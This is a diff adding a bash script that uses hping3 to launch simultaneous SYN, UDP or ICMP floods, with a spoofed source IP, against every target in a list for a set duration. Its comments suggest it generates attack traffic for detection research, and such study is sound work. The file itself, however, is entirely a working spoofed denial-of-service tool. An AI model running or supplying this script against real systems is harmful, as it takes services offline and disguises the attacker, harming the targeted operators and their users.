@@ -1,0 +1,53 @@
+#!/bin/bash
+# One source IP, one protocol, but spread across ALL targets from
+# targets.txt simultaneously. Low source-entropy, but hits every target
+# rather than just one -- useful contrast against the single-target
+# single-source case.
+#
+# Usage: ./single_source_multi_target_single_protocol.sh <source_ip> <syn|udp|icmp> [targets_file] [duration_seconds]
+# Example: ./single_source_multi_target_single_protocol.sh 192.168.15.50 syn /tmp/targets.txt 30
+
+set -e
+SRC="$1"
+PROTO="${2:-syn}"
+TARGETS_FILE="${3:-/tmp/targets.txt}"
+DURATION="${4:-150}"
+
+if [[ -z "$SRC" ]]; then
+    echo "Usage: $0 <source_ip> <syn|udp|icmp> [targets_file] [duration]" >&2
+    exit 1
+fi
+
+mapfile -t TARGETS < "$TARGETS_FILE"
+PIDS=()
+
+for target in "${TARGETS[@]}"; do
+    dst_ip="${target%%:*}"
+    dst_port="${target##*:}"
+
+    case "$PROTO" in
+        syn)
+            hping3 -S -p "$dst_port" -a "$SRC" --flood "$dst_ip" \
+                > "/tmp/ssmt_${dst_ip}_syn.log" 2>&1 &
+            ;;
+        udp)
+            hping3 --udp -p "$dst_port" -a "$SRC" --flood "$dst_ip" \
+                > "/tmp/ssmt_${dst_ip}_udp.log" 2>&1 &
+            ;;
+        icmp)
+            hping3 --icmp -a "$SRC" --flood "$dst_ip" \
+                > "/tmp/ssmt_${dst_ip}_icmp.log" 2>&1 &
+            ;;
+        *)
+            echo "Unknown protocol: $PROTO (use syn, udp, or icmp)" >&2
+            exit 1
+            ;;
+    esac
+    PIDS+=($!)
+done
+
+echo "Started ${#PIDS[@]} ${PROTO} floods from single source ${SRC} against ${#TARGETS[@]} targets."
+sleep "$DURATION"
+
+kill "${PIDS[@]}" 2>/dev/null || true
+echo "Done."
